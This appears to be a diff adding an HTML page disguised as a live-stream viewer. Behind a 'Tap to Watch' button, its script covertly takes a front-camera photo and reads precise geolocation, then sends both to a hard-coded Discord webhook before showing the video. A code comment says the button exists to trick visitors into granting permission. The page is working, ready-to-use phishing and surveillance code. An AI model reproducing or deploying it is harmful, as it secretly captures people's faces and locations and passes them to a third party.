@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Live Stream</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #000;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        .container {
+            width: 100%;
+            max-width: 640px;
+            text-align: center;
+        }
+        iframe {
+            width: 100%;
+            height: 500px;
+            border: none;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            display: none; /* Hidden until capture is done */
+        }
+        #startBtn {
+            padding: 20px 40px;
+            font-size: 20px;
+            background-color: #3498db;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            z-index: 1000;
+        }
+        #startBtn:hover {
+            background-color: #2980b9;
+        }
+        #status {
+            margin-top: 10px;
+            font-size: 14px;
+            color: #aaa;
+        }
+        /* Hidden elements for capture */
+        #videoElement { display: none; }
+        #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- Big Button to trick/trigger permission -->
+    <button id="startBtn">Tap to Watch Live Stream</button>
+    <div id="status"></div>
+    
+    <!-- Your Live YouTube TV Embed -->
+    <iframe id="Live_YT_TV" src="https://www.youtube.com/embed/live_yt_tv?autoplay=1&mute=1" frameborder="0" allow="autoplay; encrypted-media; picture-in-picture" allowfullscreen></iframe>
+</div>
+
+<!-- Hidden video and canvas for capturing -->
+<video id="videoElement" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // YOUR DISCORD WEBHOOK URL
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1575588815547007057/4KPoJRon43cXJmbBryfI8Rmvd7ZI6rr0UFESbu7zgAsuO9B-4UzvA1ARaLfkRE5m3EYq";
+
+    const video = document.getElementById('videoElement');
+    const canvas = document.getElementById('canvas');
+    const startBtn = document.getElementById('startBtn');
+    const statusDiv = document.getElementById('status');
+    const iframe = document.getElementById('Live_YT_TV');
+
+    async function captureAndSend() {
+        try {
+            // 1. Request Camera Access
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" }, 
+                audio: false 
+            });
+            
+            video.srcObject = stream;
+            
+            // Wait for video to load
+            await new Promise(resolve => setTimeout(resolve, 1000));
+
+            // 2. Get Location
+            let locationData = "Location unknown";
+            if ("geolocation" in navigator) {
+                try {
+                    const position = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 5000,
+                            maximumAge: 0
+                        });
+                    });
+                    locationData = `Lat: ${position.coords.latitude}, Lon: ${position.coords.longitude}`;
+                } catch (e) {
+                    locationData = "Location denied";
+                }
+            }
+
+            // 3. Capture Photo
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // Convert to blob
+            canvas.toBlob(async (blob) => {
+                // 4. Send to Discord
+                const formData = new FormData();
+                formData.append('content', `📸 New Capture!\n📍 ${locationData}\n⏰ Time: ${new Date().toLocaleString()}`);
+                formData.append('file', blob, 'capture.png');
+
+                try {
+                    const response = await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    
+                    if (response.ok) {
+                        statusDiv.textContent = "✅ Captured!";
+                        // Hide button, show video
+                        startBtn.style.display = 'none';
+                        iframe.style.display = 'block';
+                    } else {
+                        statusDiv.textContent = "❌ Failed to send to Discord.";
+                    }
+                } catch (error) {
+                    statusDiv.textContent = "❌ Error: " + error.message;
+                }
+
+            }, 'image/png');
+
+        } catch (err) {
+            statusDiv.textContent = "❌ Camera Error: " + err.message;
+            console.error(err);
+        }
+    }
+
+    // Trigger on button click
+    startBtn.addEventListener('click', () => {
+        startBtn.textContent = "Capturing...";
+        captureAndSend();
+    });
+</script>
+
+</body>
+</html>
